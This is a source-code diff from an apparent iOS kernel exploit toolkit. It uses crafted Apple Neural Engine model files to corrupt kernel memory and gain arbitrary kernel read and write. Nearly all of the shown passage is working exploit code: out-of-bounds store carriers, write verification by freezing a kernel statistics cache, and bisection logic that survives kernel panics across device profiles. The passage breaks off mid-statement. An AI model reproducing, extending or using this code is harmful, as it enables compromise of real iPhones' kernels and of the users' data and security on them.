@@ -32,8 +32,10 @@ static const uint64_t kReadEnvelopeOffset = 0x2750ULL;
 // H18's native type-1 descriptors are required to reach the vulnerable map
 // classifier.  A second class-4 pair temporarily restores x19 from this tiny
 // scratch procedure, whose sole type-10 descriptor takes the no-output helper
-// path after the target has been cleared.  Keep it below the Duo read relay's
-// post-object link at +0x2710.
+// path after the target has been cleared.  Keep it below the read relay's
+// post-object link at +0x2710, which is not Duo-specific: every 24A-era ANE
+// kext dereferences it, the A13's 10.19.6 included (42 loads of +0x2710 in its
+// __TEXT_EXEC against ZERO in 24B156's 10.102.4).
 static const uint64_t kZeroRedirectProcedureOffset = 0x2500ULL;
 static const uint64_t kZeroRedirectVectorOffset = 0x2620ULL;
 static const uint64_t kZeroRedirectDescriptorOffset = 0x2640ULL;
@@ -389,6 +391,14 @@ static NSData *HostVMInfo64Copy(NSUInteger calls,
     return [NSData dataWithBytes:&stats length:sizeof(stats)];
 }
 
+// A value no HOST_VM_INFO64 statistic can reach, so raising one lane of a
+// frozen snapshot to it and reading it back proves a store landed rather than
+// a counter moved.  "TERMINUS" in ASCII, which also makes it plain in a dump.
+// "ZEROPROB": a value the max carrier can raise any zeroed scratch qword
+// to, so that a following zero64 has something to lower.
+static const uint64_t kZeroProbeMagic = 0x5a45524f50524f42ULL;
+static const uint64_t kWriteVerifyMagic = 0x5445524d494e5553ULL;
+
 // Allocation-free variant for the race hot path: the exploit's own ANE churn
 // corrupts the app heap, and even a 16-byte NSData allocation can abort in
 // libmalloc right when the trigger needs to proceed.  Fill a caller-provided
@@ -536,6 +546,19 @@ static uint64_t Read64(NSData *data, NSUInteger offset) {
     return value;
 }
 
+static NSUInteger QwordDiffCount(NSData *a, NSData *b) {
+    if (a == nil || b == nil || a.length != b.length ||
+        a.length < sizeof(uint64_t)) {
+        return NSUIntegerMax;
+    }
+    NSUInteger diffs = 0;
+    for (NSUInteger offset = 0; offset + sizeof(uint64_t) <= b.length;
+         offset += 8) {
+        if (Read64(a, offset) != Read64(b, offset)) ++diffs;
+    }
+    return diffs;
+}
+
 static BOOL Write32(NSMutableData *data, NSUInteger offset, uint32_t value) {
     if (offset > data.length || sizeof(value) > data.length - offset) return NO;
     memcpy((uint8_t *)data.mutableBytes + offset, &value, sizeof(value));
@@ -553,15 +576,28 @@ static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
         strcmp(profile->readTemplate, "read_h12_template") == 0;
 }
 
+// The shipped read_h12_template.hwx body carries ONE plane quartet, baked into
+// its four planar maps, and PatchH12NativeReadCarrier rewrites map+0x64 from
+// the profile before every load.  So the quartet below identifies the BODY and
+// the profile says where to aim it.  Resolving the layout against the profile
+// instead -- as both this match and KRWHWXResolveNativeReadLayout did -- makes
+// the body unretargetable: the resolver locates the four maps BY their baked
+// plane values, so a profile naming any other pair finds nothing and the row is
+// rejected before it can be tried.  That is why the A13-on-24A446 rows could
+// not be aimed at saved x26, which is the register their kext restores its
+// result pointer from.  It also tightens the check it replaces: a diagnostic
+// body carrying the immediate-frame 87/88/103/104 quartet is now refused
+// outright instead of being accepted whenever a profile happened to name it.
+static const uint32_t kH12NativeReadTemplatePlanes[KRWHWXNativeReadMapCount] = {
+    235, 251, 236, 252,
+};
+
 static BOOL H12NativeReadCarrierMatchesProfile(
     NSData *source,
     const KRWTargetProfile *profile,
     const KRWHWXNativeReadLayout *layout) {
     if (!profile || !layout || !layout->vectorCapacityRecords) return NO;
-    const uint32_t expectedPlanes[KRWHWXNativeReadMapCount] = {
-        profile->readSinkLowPlane, 251,
-        profile->readSinkHighPlane, 252,
-    };
+    const uint32_t *expectedPlanes = kH12NativeReadTemplatePlanes;
     uint32_t groupSymbol = 0;
     for (NSUInteger index = 0;
          index < KRWHWXNativeReadMapCount; ++index) {
@@ -785,6 +821,38 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     BOOL _exactScratchChunkIncomplete;
     NSUInteger _exactScratchFieldLimit;
     NSUInteger _exactScratchNextIndex;
+    // Carrier bring-up bisection.  Each exact-scratch field is its own carrier
+    // load, so a field whose carrier the parser mishandles panics the kernel
+    // and reboots the device.  The plan below survives that reboot on disk,
+    // which makes the field recoverable by halving the write count per launch
+    // rather than by reading a transcript the panic truncated.
+    BOOL _bringUpActive;
+    BOOL _bringUpHarvest;
+    // Issue the write carrier with the read carrier's in-range sink
+    // planes, to learn whether the BODY loads without writing kernel
+    // memory.  Never produces a write; see write64MaxAtAddress.
+    BOOL _bringUpProbePlanes;
+    // Set when the kext accepted a write carrier that the pinned
+    // signature says it should have refused, so the composer knows to
+    // settle the question by reading the target back.
+    BOOL _lastMaxOutcomeUnpinned;
+    // Guards that read-back against re-entering the write path.
+    // Set once a write has been OBSERVED to land, by the relay probe.
+    BOOL _writeStoreConfirmed;
+    BOOL _zeroCarrierConfirmed;
+    uint64_t _zeroViaSinkTarget;
+    BOOL _sinkZeroIssued;
+    // Bring-up plan asked for that probe.
+    BOOL _bringUpVerifyWrites;
+    // Inside that probe, where an unconfirmed store must not halt the
+    // run -- the probe is what confirms it.
+    BOOL _inWriteVerification;
+    BOOL _bringUpConverged;
+    NSUInteger _bringUpLow;
+    NSUInteger _bringUpHigh;
+    NSUInteger _bringUpTrial;
+    NSUInteger _bringUpTotal;
+    NSUInteger _bringUpRuns;
     NSUInteger _maxWriteValueSlotMask;
     NSUInteger _h18ZeroDescriptorTypes[2];
     BOOL _zeroRedirectScratchReady;
@@ -901,6 +969,7 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
                    zeroLoadResult:(KRWModelLoadResult * _Nullable * _Nullable)zeroLoadResult
                     maxLoadResult:(KRWModelLoadResult * _Nullable * _Nullable)maxLoadResult
                             error:(NSError **)error;
+- (BOOL)confirmWriteStoreWithError:(NSError **)error;
 - (BOOL)write64MaxAtAddress:(uint64_t)address
                        value:(uint64_t)value
                   loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
@@ -1008,7 +1077,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 }
 
 - (BOOL)prefersBulkProof {
-    return UsesH12NativeReadCarrier(_profile);
+    // The bulk probe is only the conformance run for a profile whose
+    // acknowledged session was actually exercised on that device and build.
+    // Every other target -- including the H12 rows whose derivation records
+    // state the bulk slots were never exercised -- runs the standard proof,
+    // which is the path those rows were validated with.
+    return UsesH12NativeReadCarrier(_profile) &&
+        (_profile->capabilities & KRWCapabilityAcknowledgedBulkSession) != 0;
 }
 
 - (NSURL *)reportURL {
@@ -1023,6 +1098,131 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         URLsForDirectory:NSDocumentDirectory inDomains:NSUserDomainMask]
         firstObject];
     return [documents URLByAppendingPathComponent:@"krw-slide-cache.plist"];
+}
+
+- (NSURL *)bringUpStateURL {
+    NSURL *documents = [[[NSFileManager defaultManager]
+        URLsForDirectory:NSDocumentDirectory inDomains:NSUserDomainMask]
+        firstObject];
+    return [documents URLByAppendingPathComponent:@"krw-bringup.plist"];
+}
+
+// Bring-up is off unless the device's own Documents directory holds the plan
+// file with enabled=YES, which the operator places there once over file
+// sharing.  A build therefore never opens the carrier gate on its own, and a
+// device that is not being bisected cannot be put into this mode by a profile
+// row, an argument or anything the kernel returns.
+- (BOOL)loadBringUpPlan {
+    NSDictionary *plan =
+        [NSDictionary dictionaryWithContentsOfURL:self.bringUpStateURL];
+    if (![plan[@"enabled"] boolValue]) return NO;
+    NSString *profile = KRWTargetProfileName(_profile);
+    // A plan carried over from another row says nothing about this one.
+    BOOL sameRow = !plan[@"profile"] ||
+        [plan[@"profile"] isEqual:profile];
+    _bringUpLow = sameRow ? [plan[@"low"] unsignedIntegerValue] : 0;
+    _bringUpHigh = sameRow ? [plan[@"high"] unsignedIntegerValue] : 0;
+    _bringUpTotal = sameRow ? [plan[@"total"] unsignedIntegerValue] : 0;
+    _bringUpRuns = sameRow ? [plan[@"runs"] unsignedIntegerValue] : 0;
+    NSUInteger trial = sameRow ? [plan[@"trial"] unsignedIntegerValue] : 0;
+    NSString *outcome = sameRow ? plan[@"outcome"] : nil;
+    NSNumber *cursor = sameRow ? plan[@"cursor"] : nil;
+    _bringUpActive = YES;
+    _bringUpHarvest = [plan[@"harvest"] boolValue];
+    // Default the loadability probe ON for a row whose write plane pair is
+    // still unpinned, and OFF for every row that has one.  For a pinned row
+    // this changes nothing.  For an unpinned row it replaces the only two
+    // things that could previously happen -- a code-26 refusal, or the
+    // out-of-bounds carrier issued at a plane pair nobody has verified -- with
+    // the one run that yields a measurement and cannot write kernel memory.
+    // Set probeWritePlanes to false explicitly to issue the real carrier and
+    // deliberately reproduce the panic.
+    _bringUpVerifyWrites = [plan[@"verifyWrites"] boolValue];
+    NSNumber *probeKey = plan[@"probeWritePlanes"];
+    _bringUpProbePlanes = probeKey != nil ? probeKey.boolValue :
+        (_profile->writeLowPlane == 0 || _profile->writeHighPlane == 0);
+    _bringUpConverged = NO;
+    if (!_bringUpConverged) {
+        // Field search. A launch that recorded a trial and never recorded
+        // surviving it is a launch the kernel ended, so that write count is
+        // the new upper bound.
+        if ([outcome isEqualToString:@"attempting"] && cursor) {
+            // The cursor names the field that launch was issuing when it
+            // stopped, which bounds the search to one field in a single run.
+            _bringUpLow = cursor.unsignedIntegerValue;
+            _bringUpHigh = _bringUpLow + 1;
+        } else if ([outcome isEqualToString:@"attempting"] && trial != 0) {
+            _bringUpHigh = trial;
+        } else if ([outcome isEqualToString:@"survived"] &&
+                   trial > _bringUpLow) {
+            _bringUpLow = trial;
+        }
+        if (_bringUpTotal == 0) {
+            // Nothing is known yet: run the whole table and let the builder
+            // record its length, so a panic still bounds the search.
+            _bringUpTrial = 0;
+        } else if (_bringUpHigh == 0) {
+            // The full table has run without a panic, so no single field is
+            // at fault and the fault lies after the scratch is built.
+            _bringUpConverged = YES;
+            _bringUpTrial = 0;
+        } else if (_bringUpHigh - _bringUpLow > 1) {
+            _bringUpTrial = _bringUpLow + (_bringUpHigh - _bringUpLow) / 2;
+        } else {
+            // low and high are adjacent: the field at index high-1 is the one.
+            _bringUpConverged = YES;
+            _bringUpTrial = _bringUpLow;
+        }
+    }
+    [self emit:[NSString stringWithFormat:
+        @"BRINGUP PLAN profile=%@ runs=%lu safe=%lu first_panic=%lu total=%lu "
+         "trial=%lu converged=%d harvest=%d probe_planes=%d",
+        profile, (unsigned long)_bringUpRuns, (unsigned long)_bringUpLow,
+        (unsigned long)_bringUpHigh, (unsigned long)_bringUpTotal,
+        (unsigned long)_bringUpTrial, _bringUpConverged,
+        _bringUpHarvest, _bringUpProbePlanes]];
+    return YES;
+}
+
+- (void)storeBringUpTrial:(NSUInteger)trial
+                    total:(NSUInteger)total
+                  outcome:(NSString *)outcome {
+    [self storeBringUpTrial:trial total:total outcome:outcome cursor:nil];
+}
+
+// The cursor is written before the field it names is issued, so a launch the
+// kernel ends leaves the exact field behind rather than a bound to halve.
+- (void)storeBringUpTrial:(NSUInteger)trial
+                    total:(NSUInteger)total
+                  outcome:(NSString *)outcome
+                   cursor:(NSNumber *)cursor {
+    if (!_bringUpActive) return;
+    NSMutableDictionary *plan = [@{
+        @"enabled": @YES,
+        @"profile": KRWTargetProfileName(_profile),
+        @"build": SysctlString("kern.osversion") ?: @"",
+        @"low": @(_bringUpLow),
+        @"high": @(_bringUpHigh),
+        @"total": @(total),
+        @"trial": @(trial),
+        @"outcome": outcome,
+        @"runs": @(_bringUpRuns + 1),
+        @"updated": Timestamp(),
+    } mutableCopy];
+    if (cursor) plan[@"cursor"] = cursor;
+    NSData *data = [NSPropertyListSerialization
+        dataWithPropertyList:plan
+                      format:NSPropertyListBinaryFormat_v1_0
+                     options:0
+                       error:nil];
+    // The record has to reach storage before the write it describes is
+    // attempted; a panic loses anything still in the page cache.
+    BOOL durable = data && DurableWriteData(self.bringUpStateURL, data);
+    if (cursor) return;
+    [self emit:[NSString stringWithFormat:
+        @"BRINGUP RECORD %@ trial=%lu total=%lu outcome=%@",
+        durable ? @"PASS" : @"FAIL", (unsigned long)trial,
+        (unsigned long)total, outcome]];
 }
 
 - (NSURL *)kernelcacheCacheURL {
@@ -1246,12 +1446,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (!_zeroTemplate) return NO;
     NSString *layoutError = nil;
     if (UsesH12NativeReadCarrier(_profile)) {
-        const uint32_t requiredPlanes[KRWHWXNativeReadMapCount] = {
-            _profile->readSinkLowPlane, 251,
-            _profile->readSinkHighPlane, 252,
-        };
         if (!KRWHWXResolveNativeReadLayout(
-                _readTemplate, requiredPlanes, &_nativeReadLayout,
+                _readTemplate, kH12NativeReadTemplatePlanes,
+                &_nativeReadLayout,
                 &layoutError)) {
             return [self fail:[NSString stringWithFormat:
                 @"native read HWX layout rejected: %@",
@@ -1333,6 +1530,23 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
     [self emit:[NSString stringWithFormat:@"TARGET %@",
         KRWTargetProfileName(_profile)]];
+    // A row that claims kernel I/O must also have had its HWX carriers
+    // exercised here. Without that, the carriers were inherited from another
+    // row: the ANE parser then runs a model this build was never shown, and
+    // the failure mode is kernel state corruption, not a returned error. Stop
+    // before any carrier reaches the kernel.
+    if ((_profile->capabilities &
+         (KRWCapabilityBootKCRead | KRWCapabilityBootKCWrite)) != 0 &&
+        (_profile->capabilities & KRWCapabilityValidatedHWXCarriers) == 0 &&
+        ![self loadBringUpPlan]) {
+        return [self fail:[NSString stringWithFormat:
+            @"%@ carries HWX carriers inherited from another row and has no "
+             "hardware run of its own; refusing to issue them. Place "
+             "krw-bringup.plist with enabled=YES in this app's Documents "
+             "directory to bisect them deliberately",
+            KRWTargetProfileName(_profile)]
+                         code:12 error:error];
+    }
     if (![self loadTemplates:error]) return NO;
 
     NSDictionary<NSString *, id> *binding = CurrentBootBinding();
@@ -1657,73 +1871,17 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return [self fail:@"HOST_VM_INFO64 relay rearmed; stopped before write setup"
                          code:95 error:error];
     }
-    if ([arguments containsObject:@"--hoststats-read-probe"]) {
-        // Freeze the HOST_VM_INFO64 cache and repoint its backing-store
-        // pointer at known kernel text.  The frozen copyout then returns
-        // those bytes to user space, which verifies the max-carrier write
-        // and gives a bounded kernel read without the ANE read carrier.
-        uint64_t control = 0;
-        uint64_t restorePtr = 0;
-        const BOOL addressOK =
-            !__builtin_add_overflow(_profile->hostVMInfo64ControlBase,
-                                    slide, &control) &&
-            !__builtin_add_overflow(_profile->hostVMInfo64DataBase,
-                                    slide, &restorePtr);
-        const uint64_t headerTarget = self.runtimeKernelBase;
-        const uint64_t textTarget = self.runtimeKernelBase +
-            (_profile->textExecBase - _profile->staticKernelBase) + 0x400;
-        kern_return_t probeReturn = KERN_FAILURE;
-        mach_msg_type_number_t probeCount = 0;
-        BOOL frozen = addressOK &&
-            [self write64MaxAtAddress:control value:UINT64_MAX error:error] &&
-            [self write64MaxAtAddress:control + 8 value:0x100 error:error];
-        NSData *frozenA = frozen ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        usleep(1600 * 1000);
-        NSData *frozenB = frozen ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        NSUInteger frozenDiffs = 0;
-        if (frozenA.length == frozenB.length && frozenA.length != 0) {
-            for (NSUInteger offset = 0;
-                 offset + sizeof(uint64_t) <= frozenB.length; offset += 8) {
-                if (Read64(frozenA, offset) != Read64(frozenB, offset)) {
-                    ++frozenDiffs;
-                }
-            }
-        } else {
-            frozenDiffs = NSUIntegerMax;
+    if ([arguments containsObject:@"--hoststats-read-probe"] ||
+        _bringUpVerifyWrites) {
+        // Diagnostic entry to the verification the normal path now performs
+        // for itself, kept so a bring-up run can report the verdict without
+        // going on to build anything on it.
+        if (![self confirmWriteStoreWithError:error]) {
+            self.ready = NO;
+            return NO;
         }
-        BOOL headerSet = frozen &&
-            [self write64MaxAtAddress:control + 0x18 value:headerTarget
-                                 error:error];
-        NSData *header = headerSet ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        uint64_t headerQ0 = header.length >= 8 ? Read64(header, 0) : ~0ULL;
-        BOOL textSet = headerSet &&
-            [self write64MaxAtAddress:control + 0x18 value:textTarget
-                                 error:error];
-        NSData *text = textSet ?
-            HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
-        uint64_t textQ0 = text.length >= 8 ? Read64(text, 0) : ~0ULL;
-        BOOL restored = headerSet &&
-            [self write64MaxAtAddress:control + 0x18 value:restorePtr
-                                 error:error];
-        NSError *ignored = nil;
-        [self zero64AtAddress:control + 8 error:&ignored];
-        [self zero64AtAddress:control error:&ignored];
-        usleep(1250 * 1000);
-        NSData *refresh = HostVMInfo64Copy(1, &probeReturn, &probeCount);
-        uint64_t refreshQ0 = refresh.length >= 8 ? Read64(refresh, 0) : ~0ULL;
-        NSString *probeLine = [NSString stringWithFormat:
-            @"HOSTSTATS_READ_PROBE control=%@ frozen=%d frozen_diffs=%lu header=%@ expected=0x100000cfeedfacf text=%@ expected_text=0x5280000fcb0901cd restored=%d refresh_q0=%@ kr=0x%x",
-            Hex64(control), frozen, (unsigned long)frozenDiffs,
-            Hex64(headerQ0), Hex64(textQ0), restored, Hex64(refreshQ0),
-            probeReturn];
-        [self emit:probeLine];
-        DurableWriteData([self relayArtifactURL:@"hoststats-read-probe.txt"],
-                         [probeLine dataUsingEncoding:NSUTF8StringEncoding]);
         self.ready = NO;
-        return [self fail:@"hoststats read probe complete" code:96
+        return [self fail:@"write store verification complete" code:96
                     error:error];
     }
     if ([arguments containsObject:@"--relay-db-probe"]) {
@@ -1765,8 +1923,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         // The chained fixup low bits match a base-0x700c000 decode, but the
         // frozen copyout does not observe a store there. Scan the nearby
-        // base-convention deltas with a zero-valued max store; a landed
-        // store shows up as a zeroed qword in the frozen copyout.
+        // base-convention deltas with a RAISING max store; a landed store
+        // shows up as the magic in the frozen copyout.  It cannot be a
+        // zero-valued store, as this scan first had it: the carrier's
+        // consumer does *p = max(*p, v), so v = 0 never changes a thing and
+        // the scan could only ever report no hit.
         const int64_t deltas[] = {0, -0x8000, 0x8000, -0x4000, 0x4000,
                                   -0x10000, 0x10000, -0x18000, 0x18000,
                                   -0x20000, 0x20000};
@@ -1784,7 +1945,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             NSError *oneError = nil;
             BOOL wrote = pre.length >= 0x50 &&
                 [self write64MaxAtAddress:candidate + 0x48
-                                     value:0 error:&oneError];
+                                     value:kWriteVerifyMagic error:&oneError];
             NSData *post = wrote ?
                 HostVMInfo64Copy(1, &probeReturn, &probeCount) : nil;
             NSUInteger diffs = 0;
@@ -1800,7 +1961,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 Read64(post, 0x48) : ~0ULL;
             [scan appendFormat:@"%+lld=%@/d%lu ", (long long)deltas[index],
                 Hex64(landed), (unsigned long)diffs];
-            if (wrote && (diffs != 0 || landed == 0)) {
+            if (wrote && (diffs != 0 || landed == kWriteVerifyMagic)) {
                 hitAddress = candidate;
                 hitDiffs = diffs;
                 break;
@@ -2117,6 +2278,24 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     const BOOL usesComposedExact = UsesComposedExactWrite(_profile);
     const BOOL writeCapable =
         (self.capabilities & KRWCapabilityArbitraryMappedWrite) != 0;
+    // Earn the right to build on this row's writes.  A row with validated
+    // carriers has a measured post-store signature that every load is held to;
+    // a row still being brought up has none, so it proves the store once, here,
+    // before anything at all depends on it.
+    if (writeCapable && !_writeStoreConfirmed &&
+        (_profile->capabilities & KRWCapabilityValidatedHWXCarriers) == 0) {
+        if (![self confirmWriteStoreWithError:error]) {
+            self.ready = NO;
+            return NO;
+        }
+        if (!_writeStoreConfirmed) {
+            self.ready = NO;
+            return [self fail:@"write store verification did not confirm a "
+                               "landed store on this build, so nothing was "
+                               "built on it; the WRITE VERIFY line says which "
+                               "leg failed" code:97 error:error];
+        }
+    }
     if (!writeCapable) {
         _exactScratchReady = NO;
         _exactDescriptorVectorNeedsRepair = NO;
@@ -2141,7 +2320,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             @"EXACT_SCRATCH RESUME context=%@ boot_local=1",
             Hex64(scratch + kExactFakeContextOffset)]];
     } else {
-        _exactScratchFieldLimit = partialChunkLimit;
+        _exactScratchFieldLimit =
+            _bringUpActive ? _bringUpTrial : partialChunkLimit;
         _exactScratchChunkIncomplete = NO;
         _exactScratchNextIndex = 0;
         if (partialResumeIndex != 0) {
@@ -2287,6 +2467,170 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
+// Settle the one question a load result cannot answer: does a max-carrier
+// store actually land in kernel memory on this build?  Every later write in a
+// run is built on the ones before it -- READ_SETUP forges a context out of
+// them and then has the kernel walk it -- so a run that assumes this and is
+// wrong walks a context that was never written.  That is how this row
+// NULL-dereferenced the kernel at AppleH11ANEInterface 0xfffffff00894fc2c
+// (ldr x0,[x19,#0x2710] -> 0, then ldr w8,[x0,#0x48]).
+//
+// THE CARRIER'S STORE IS MONOTONIC.  Its consumer does
+//     ldr x8,[x24] ; ldr x9,[..] ; cmp x8,x9 ; csel x8,x8,x9,hi ; str x8,[x24]
+// at 0xfffffff00895253c on 10.19.6 (the same five instructions through x25 at
+// 0xfffffff008943a68 on 10.102.4), which is *p = max(*p, v) unsigned.  A leg
+// that asks it to LOWER a value cannot land whatever the kext does, and so
+// says nothing about the primitive.  The first version of this verification
+// got exactly that wrong: it repointed the cache's backing-store pointer from
+// __DATA (0xfffffff00ad29650 static) down to the Mach-O header and to kernel
+// text, both of which sit BELOW it, and then read NO-STORE off two no-ops on
+// a device whose freeze had just landed.  Every leg below raises, and the leg
+// that decides the verdict touches statistics only -- never a pointer -- so no
+// half-applied write can leave behind an address the kernel will follow.
+- (BOOL)confirmWriteStoreWithError:(NSError **)error {
+    uint64_t control = 0;
+    uint64_t relay = 0;
+    if (__builtin_add_overflow(_profile->hostVMInfo64ControlBase, self.slide,
+                               &control) ||
+        __builtin_add_overflow(_profile->hostVMInfo64DataBase, self.slide,
+                               &relay)) {
+        return [self fail:@"HOST_VM_INFO64 verification addresses overflow"
+                         code:98 error:error];
+    }
+    kern_return_t kr = KERN_FAILURE;
+    mach_msg_type_number_t count = 0;
+    // A leg that does not issue is reported in the verdict, not raised to the
+    // caller: this method answers a question and returns YES for an answer of
+    // either sign, so it must not leave an error behind on a confirmed store.
+    NSError *legError = nil;
+    _inWriteVerification = YES;
+
+    // Negative control, taken first and unfrozen: the statistics have to move
+    // on their own.  Without it a quiet device would make frozen_diffs == 0
+    // mean nothing at all.
+    NSData *liveA = HostVMInfo64Copy(1, &kr, &count);
+    usleep(1600 * 1000);
+    NSData *liveB = HostVMInfo64Copy(1, &kr, &count);
+    const NSUInteger liveDiffs = QwordDiffCount(liveA, liveB);
+
+    // Leg 1, raising: timestamp to the far future and the count up, so the
+    // kernel serves the cached copy instead of recomputing it per call.
+    const BOOL frozen =
+        [self write64MaxAtAddress:control value:UINT64_MAX error:&legError] &&
+        [self write64MaxAtAddress:control + 8 value:0x100 error:&legError];
+    NSData *frozenA = frozen ? HostVMInfo64Copy(1, &kr, &count) : nil;
+    usleep(1600 * 1000);
+    NSData *frozenB = frozen ? HostVMInfo64Copy(1, &kr, &count) : nil;
+    const NSUInteger frozenDiffs = QwordDiffCount(frozenA, frozenB);
+
+    // Leg 2, raising, and the one that decides it: lift one lane of the frozen
+    // snapshot to a value no statistic can reach and read it back out of the
+    // copyout.  +0x48 is vm_statistics64.hits, a counter that only climbs, and
+    // it is the very lane the read path returns its low half through -- so
+    // this exercises the channel the run is about to use.
+    const uint64_t original =
+        frozenB.length >= 0x50 ? Read64(frozenB, 0x48) : ~0ULL;
+    const BOOL raisable = frozen && frozenB.length >= 0x50 &&
+        original < kWriteVerifyMagic;
+    const BOOL magicSet = raisable &&
+        [self write64MaxAtAddress:relay + 0x48 value:kWriteVerifyMagic
+                            error:&legError];
+    NSData *magic = magicSet ? HostVMInfo64Copy(1, &kr, &count) : nil;
+    const uint64_t magicQ =
+        magic.length >= 0x50 ? Read64(magic, 0x48) : ~0ULL;
+
+    // Unfreeze.  The kernel then recomputes the whole snapshot, which puts the
+    // lane back by itself; only if it does not do we spend two more carrier
+    // loads composing the old value in through the zero carrier.
+    NSError *ignored = nil;
+    [self zero64AtAddress:control + 8 error:&ignored];
+    [self zero64AtAddress:control error:&ignored];
+    usleep(1250 * 1000);
+    NSData *refresh = HostVMInfo64Copy(1, &kr, &count);
+    const uint64_t refreshQ =
+        refresh.length >= 0x50 ? Read64(refresh, 0x48) : ~0ULL;
+    BOOL laneRecovered = refresh != nil && refreshQ != kWriteVerifyMagic;
+    if (!laneRecovered && original != ~0ULL) {
+        laneRecovered = [self bootstrapWrite64AtAddress:relay + 0x48
+                                                  value:original
+                                                  error:&ignored];
+    }
+
+    const BOOL storeLanded = magicQ == kWriteVerifyMagic;
+    const BOOL controlMoved = liveDiffs != NSUIntegerMax && liveDiffs > 0;
+    const BOOL freezeLanded = frozen && frozenDiffs == 0 && controlMoved;
+    _writeStoreConfirmed = storeLanded;
+    NSString *verdict = storeLanded ? @"STORES" :
+        (!raisable ? @"INCONCLUSIVE" :
+            (freezeLanded ? @"FREEZE-ONLY" : @"NO-STORE"));
+    NSString *reason = nil;
+    if (storeLanded) {
+        reason = @"a max carrier raised the frozen snapshot's hits lane to the "
+                  "magic and the copyout read it back, so the plane pair does "
+                  "reach the max store's pointer register on this build";
+    } else if (!frozen) {
+        reason = @"the cache freeze itself did not issue, so nothing was "
+                  "measured";
+    } else if (!raisable) {
+        reason = @"the hits lane already holds a value at or above the magic, "
+                  "which this monotonic carrier cannot be asked to lower, so "
+                  "nothing was measured; raise kWriteVerifyMagic above it";
+    } else if (freezeLanded) {
+        reason = @"the control record took the write -- two frozen reads 1.6s "
+                  "apart agreed while the unfrozen pair differed -- but the "
+                  "snapshot lane did not, so the store lands at some addresses "
+                  "and not others";
+    } else if (!controlMoved) {
+        reason = @"the unfrozen statistics did not move either, so the freeze "
+                  "leg proves nothing and the verdict rests on the lane alone, "
+                  "which did not take the magic";
+    } else {
+        reason = @"the statistics kept moving while frozen and the lane never "
+                  "took the magic, so the carrier is not performing the "
+                  "out-of-bounds store on this build";
+    }
+    NSString *probeLine = [NSString stringWithFormat:
+        @"WRITE_VERIFY_PROBE control=%@ relay=%@ live_diffs=%ld frozen=%d frozen_diffs=%ld lane=%@ original=%@ observed=%@ expected=0x5445524d494e5553 refresh=%@ lane_recovered=%d kr=0x%x",
+        Hex64(control), Hex64(relay),
+        liveDiffs == NSUIntegerMax ? -1L : (long)liveDiffs, frozen,
+        frozenDiffs == NSUIntegerMax ? -1L : (long)frozenDiffs,
+        Hex64(relay + 0x48), Hex64(original), Hex64(magicQ), Hex64(refreshQ),
+        laneRecovered, kr];
+    [self emit:probeLine];
+    [self emit:[NSString stringWithFormat:
+        @"WRITE VERIFY verdict=%@ store_landed=%d freeze_landed=%d "
+         "live_moved=%d -- %@",
+        verdict, storeLanded, freezeLanded, controlMoved, reason]];
+    _inWriteVerification = NO;
+    DurableWriteData([self relayArtifactURL:@"write-verify.txt"],
+                     [probeLine dataUsingEncoding:NSUTF8StringEncoding]);
+    return YES;
+}
+
+// H12's zero carrier is expected to load to completion; every other carrier
+// is expected to reach the pinned post-store failure. When a target takes the
+// other branch the per-operation line alone cannot say why, so publish the
+// load result itself for the first few occurrences of each operation.
+- (void)emitCarrierResult:(KRWModelLoadResult *)result
+                       op:(NSString *)op
+                 expected:(NSString *)expected {
+    static NSUInteger emitted;
+    if (_suppressLogging || emitted >= 6) return;
+    ++emitted;
+    if (!result) {
+        [self emit:[NSString stringWithFormat:
+            @"%@ CARRIER_RESULT expected=%@ result=missing", op, expected]];
+        return;
+    }
+    [self emit:[NSString stringWithFormat:
+        @"%@ CARRIER_RESULT expected=%@ loaded=%d handle=%llu inputs=%u "
+         "outputs=%u exception=%d error=%@/%ld chain=%@",
+        op, expected, result.loaded, result.programHandle, result.numInputs,
+        result.numOutputs, result.exceptionRaised,
+        result.loadError.domain ?: @"none", (long)result.loadError.code,
+        result.errorChain ?: @"none"]];
+}
+
 - (BOOL)expectedFailResult:(KRWModelLoadResult *)result
                         op:(NSString *)op
                      error:(NSError **)error {
@@ -2302,6 +2646,74 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         (result.loadError.code == 53 || result.loadError.code == 59) &&
         underlying.unsignedIntValue == 1 && stage.unsignedIntValue == 4;
     if (!expected) {
+        // The pinned outcome is this carrier's SIGNATURE on the devices it was
+        // built against -- the store corrupts enough state that the load is
+        // refused at stage 4 -- and not a condition the store has to meet.  A
+        // kext that accepts the body instead has not thereby failed to store,
+        // and a row still being brought up has no measured signature of its own
+        // to be held to.  Insisting on the imported one stops the run before
+        // anything can be read back, which is the one thing that would settle
+        // it.  So on a row without validated carriers, let a clean load through
+        // once, loudly, and leave the verdict to the read-back.
+        BOOL cleanLoad = result != nil && !result.exceptionRaised &&
+            result.loaded && result.loadError == nil;
+        BOOL unvalidated =
+            (_profile->capabilities & KRWCapabilityValidatedHWXCarriers) == 0;
+        if (cleanLoad && unvalidated) {
+            // This kext takes the body instead of refusing it after the store,
+            // so on a full run this line would repeat for every one of some
+            // ninety field writes and bury the lines that decide anything.
+            // Say it in full a few times, then once to say it is being kept
+            // quiet, and leave the verdict to the verification.
+            static NSUInteger unpinnedEmitted;
+            if (unpinnedEmitted >= 4) {
+                if (unpinnedEmitted == 4) {
+                    ++unpinnedEmitted;
+                    [self emit:@"UNPINNED OUTCOME further occurrences "
+                                "suppressed: this row's kext accepts every "
+                                "carrier it is given, and the store was "
